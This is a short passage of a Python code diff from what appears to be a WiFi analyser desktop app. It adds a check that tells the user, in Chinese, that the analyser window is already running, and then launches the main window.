+            else "分析台已在运行，请从任务栏切换到「WiFi 分析台」窗口。")
+        return
+
     win = WifiAnalyzerWindow(db_path)
     win.show()
     sys.exit(app.exec())
